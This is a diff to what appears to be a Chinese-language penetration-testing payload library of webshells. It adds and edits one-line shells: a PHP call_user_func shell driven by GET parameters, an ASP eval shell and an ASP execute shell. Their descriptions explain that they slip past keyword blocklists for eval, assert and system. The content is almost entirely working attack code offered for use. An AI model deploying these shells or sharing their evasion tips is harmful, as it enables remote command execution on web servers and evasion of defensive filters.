@@ -2,7 +2,7 @@
   "kind": "payload",
   "version": 1,
   "group": "WebShell 与内存马",
-  "categories": ["PHP", "JSP", "ASPX", "内存马思路", "检测与加固"],
+  "categories": ["PHP","JSP","ASPX","内存马思路","检测与加固","ASP"],
   "items": [
     {
       "id": "webshell-php-post",
@@ -213,10 +213,10 @@
     },
     {
       "id": "webshell-php-two-param",
-      "title": "双参数动态调用",
+      "title": "call_user_func 动态调用",
       "category": "PHP",
-      "code": "<?php $_GET['a']($_GET['b']); ?>",
-      "desc": "函数名与参数都由请求控制，便于现场切换执行方式，绕过固定函数黑名单。",
+      "code": "<?php call_user_func($_GET['f'],$_GET['c']); ?>",
+      "desc": "函数名与参数都由请求控制，避开 eval、assert、system 等固定关键字黑名单。",
       "tags": [
         "webshell",
         "php",
@@ -303,8 +303,8 @@
     },
     {
       "id": "webshell-aspx-eval",
-      "title": "ASPX eval 执行",
-      "category": "ASPX",
+      "title": "ASP eval 执行",
+      "category": "ASP",
       "code": "<%eval(Request.Item[\"cmd\"])%>",
       "desc": "ASP 的 eval 直接执行表达式，体积小，需确认目标使用 VBScript 引擎。",
       "tags": [
@@ -342,6 +342,21 @@
       ],
       "vars": [],
       "risk": "safe",
+      "source": "公开资料"
+    },
+    {
+      "id": "webshell-asp-execute",
+      "title": "ASP execute 执行",
+      "category": "ASP",
+      "code": "<%execute request(\"c\")%>",
+      "desc": "ASP 原生 execute 直接执行请求传入的语句，无需额外组件。",
+      "tags": [
+        "webshell",
+        "asp",
+        "execute"
+      ],
+      "vars": [],
+      "risk": "danger",
       "source": "公开资料"
     }
   ]
